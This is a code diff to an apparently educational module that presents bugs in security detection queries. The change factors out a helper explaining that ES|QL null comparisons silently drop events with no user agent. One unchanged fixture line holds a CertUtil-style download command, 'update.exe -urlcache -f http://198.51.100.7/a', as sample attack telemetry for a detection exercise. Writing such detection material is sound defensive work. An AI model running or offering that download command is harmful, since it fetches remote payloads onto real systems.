@@ -33,6 +33,13 @@ const alerts = (yes: boolean, wanted: boolean): Answer => ({ text: yes ? 'Alert'
 /** Kusto's `has`, close enough for these command lines: the text between characters that are not letters or digits. */
 const has = (text: string, term: string) => new RegExp(`(^|[^a-z0-9])${term.replace(/^\W/, '')}($|[^a-z0-9])`, 'i').test(text);
 
+/**
+ * Whether the exclusion of the health probe keeps an event. In ES|QL a comparison with null is null, and
+ * WHERE keeps only what is true, so the query as found drops an event without a user agent.
+ */
+export const keepsAgent = (agent: string | null, corrected: boolean) =>
+  agent === null ? corrected : agent !== 'HealthProbe/2.1';
+
 /** Shannon entropy of a text in bits a character, as `ut_shannon` computes it. */
 export function entropy(text: string): number {
   const counts = new Map<string, number>();
@@ -85,7 +92,6 @@ const SIGN_INS = [
 const CHANGE = { app: 'Holiday planner', permission: 'User.Read' };
 const WATCHED = ['Mail.ReadWrite', 'RoleManagement.ReadWrite.Directory'];
 const COPY = { file: 'update.exe', original: 'CertUtil.exe', line: 'update.exe -urlcache -f http://198.51.100.7/a' };
-const AGENT: string | null = null;
 
 export const BUGS: readonly Bug[] = [
   {
@@ -127,8 +133,7 @@ export const BUGS: readonly Bug[] = [
     rows: [['chen', 'failure', '(none)']],
     hot: [0],
     should: 'Alert',
-    // In ES|QL a comparison with null is null, and WHERE keeps only what is true.
-    answer: (corrected) => alerts(AGENT === null ? corrected : AGENT !== 'HealthProbe/2.1', true),
+    answer: (corrected) => alerts(keepsAgent(null, corrected), true),
     why: 'In ES|QL, comparing a missing value with != gives neither true nor false, and WHERE drops the event. A script that sends no user agent is excluded together with the probe.',
   },
   {
